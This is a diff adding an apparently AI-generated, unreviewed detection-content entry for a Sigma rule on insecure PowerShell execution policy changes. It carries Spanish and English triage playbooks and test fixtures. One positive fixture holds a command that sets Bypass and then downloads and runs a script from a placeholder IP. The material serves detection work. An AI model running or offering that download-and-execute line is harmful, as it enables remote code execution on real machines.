@@ -1,0 +1,129 @@
+{
+  "rule": {
+    "id": "61d0475c-173f-4844-86f7-f3eebae1c66b",
+    "title": "Change PowerShell Policies to an Insecure Level - PowerShell",
+    "level": "medium",
+    "status": "test",
+    "author": "frack113",
+    "path": "windows/powershell/powershell_script/posh_ps_set_policies_to_unsecure_level.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/powershell/powershell_script/posh_ps_set_policies_to_unsecure_level.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Un bloque de script de PowerShell ejecutó Set-ExecutionPolicy con el valor Bypass o Unrestricted, lo que debilita los controles de ejecución de scripts en el equipo. Puede tratarse de una tarea administrativa o de un atacante que se prepara para ejecutar scripts no confiables.",
+      "what_it_detects": "Registros de Script Block Logging (evento 4104) donde ScriptBlockText contiene 'Set-ExecutionPolicy' y además 'Unrestricted' o 'bypass'. Se excluye el comando oficial de instalación de Chocolatey.",
+      "why_it_matters": "La política de ejecución no es una barrera de seguridad, pero atacantes y malware suelen fijarla en Bypass o Unrestricted para ejecutar scripts sin advertencias ni validación de firma. Corresponde al abuso de PowerShell para ejecución (ATT&CK T1059.001).",
+      "triage_steps": [
+        "Lea el ScriptBlockText completo: identifique el valor de la política, el -Scope (Process, CurrentUser, LocalMachine) y el código posterior, como descargas, IEX o cadenas codificadas.",
+        "Identifique usuario y equipo (Computer, UserID). Confirme si la cuenta es administrativa o de servicio y si se espera que gestione PowerShell.",
+        "Reconstruya bloques divididos con ScriptBlockId y revise el campo Path para saber si se ejecutó un archivo de script en disco.",
+        "Pivotee a creación de procesos en el mismo equipo +/- 15 minutos: identifique el proceso padre de powershell.exe (Office, navegador, wscript o herramienta remota).",
+        "Busque actividad posterior en la misma ventana: conexiones de red, archivos nuevos, tareas programadas, servicios o claves Run del registro.",
+        "Revise las reglas relacionadas de registro y creación de procesos, y alertas previas del mismo usuario o equipo."
+      ],
+      "false_positives": [
+        "Scripts de administradores o herramientas de despliegue que fijan Bypass en el ámbito Process antes de ejecutar scripts internos.",
+        "Instaladores y gestión de configuración (SCCM, Intune, Ansible, DSC) que cambian la política de forma temporal.",
+        "Desarrolladores que configuran Unrestricted para CurrentUser en sus propias estaciones de trabajo."
+      ],
+      "response_steps": [
+        "Verifique con el usuario o el responsable del activo si el cambio y el script ejecutado eran esperados y estaban aprobados.",
+        "Si no lo eran, aísle el endpoint y recolecte los logs de PowerShell, los archivos de script y los datos del proceso padre.",
+        "Elimine payloads, persistencia o herramientas descargadas y restablezca la política de ejecución, de preferencia mediante GPO.",
+        "Restablezca las credenciales de la cuenta si se confirma el compromiso y excluya de forma acotada los scripts administrativos verificados."
+      ],
+      "severity_rationale": "El nivel medio es adecuado porque el cambio suele ser administrativo legítimo, pero también es un paso previo habitual a la ejecución de PowerShell malicioso."
+    },
+    "en": {
+      "summary": "A PowerShell script block called Set-ExecutionPolicy with the value Bypass or Unrestricted, which weakens script execution controls on the host. It can be routine admin work or an attacker preparing to run untrusted scripts.",
+      "what_it_detects": "Script Block Logging (event 4104) records where ScriptBlockText contains 'Set-ExecutionPolicy' and either 'Unrestricted' or 'bypass'. The official Chocolatey install one-liner is excluded.",
+      "why_it_matters": "The execution policy is not a security boundary, but attackers and malware often set it to Bypass or Unrestricted so their scripts run without prompts or signing checks. This is PowerShell abuse for execution (ATT&CK T1059.001).",
+      "triage_steps": [
+        "Read the full ScriptBlockText: note the policy value, the -Scope (Process, CurrentUser, LocalMachine) and any code that follows, such as downloads, IEX or encoded strings.",
+        "Identify the user and host (Computer, UserID). Check whether the account is an admin or service account expected to manage PowerShell settings.",
+        "Rebuild multi-part script blocks using ScriptBlockId, and check the Path field to see if a script file on disk was run.",
+        "Pivot to process creation on the same host within +/- 15 minutes: find the powershell.exe parent process (e.g. Office, browser, wscript or a remote management tool).",
+        "Look for follow-on activity in the same window: network connections, new files, scheduled tasks, services or registry Run keys.",
+        "Check the related registry and process-creation rules and earlier alerts for the same user or host."
+      ],
+      "false_positives": [
+        "Administrator scripts or deployment tools that set Bypass for the Process scope before running signed internal scripts.",
+        "Software installers and configuration management (SCCM, Intune, Ansible, DSC) that change the policy temporarily.",
+        "Developers setting Unrestricted for CurrentUser on their own workstations."
+      ],
+      "response_steps": [
+        "Verify with the user or the asset owner whether the change and the script that ran were expected and approved.",
+        "If not expected, isolate the endpoint and collect the PowerShell logs, the script files and the parent process details.",
+        "Remove any payloads, persistence or downloaded tools found, then restore the execution policy, using Group Policy where possible.",
+        "Reset credentials of the involved account if compromise is confirmed, and add verified admin scripts to a tuned exclusion."
+      ],
+      "severity_rationale": "Medium fits because the change is often legitimate admin work, but it is also a common early step before running malicious PowerShell."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Script block sets the execution policy to Bypass for the process and then downloads and runs a remote script.",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "UserID": "ANDES\\jperez",
+          "ScriptBlockId": "3f2a9c1e-7b4d-4e21-9a6f-1c2d3e4f5a6b",
+          "Path": "",
+          "ScriptBlockText": "Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force; IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.15/stage.ps1')"
+        }
+      },
+      {
+        "description": "Execution policy set to Unrestricted for the current user from a script file.",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0207.andes.example.com",
+          "UserID": "ANDES\\mrojas",
+          "ScriptBlockId": "9d8c7b6a-5e4f-4a3b-8c2d-1e0f9a8b7c6d",
+          "Path": "C:\\Users\\mrojas\\Downloads\\setup.ps1",
+          "ScriptBlockText": "Set-ExecutionPolicy Unrestricted -Scope CurrentUser -Force"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Official Chocolatey install one-liner; it uses Bypass but the Chocolatey filter excludes it.",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "UserID": "ANDES\\admin.it",
+          "ScriptBlockId": "1a2b3c4d-5e6f-4a7b-8c9d-0e1f2a3b4c5d",
+          "Path": "",
+          "ScriptBlockText": "Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::SecurityProtocol = [System.Net.ServicePointManager]::SecurityProtocol -bor 3072; iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))"
+        }
+      },
+      {
+        "description": "Execution policy set to RemoteSigned, which is not an insecure value targeted by the rule.",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "SRV-APP-03.andes.example.com",
+          "UserID": "ANDES\\admin.it",
+          "ScriptBlockId": "5c4b3a29-1807-4f6e-9d5c-4b3a29180716",
+          "Path": "C:\\Scripts\\baseline.ps1",
+          "ScriptBlockText": "Set-ExecutionPolicy -ExecutionPolicy RemoteSigned -Scope LocalMachine -Force"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
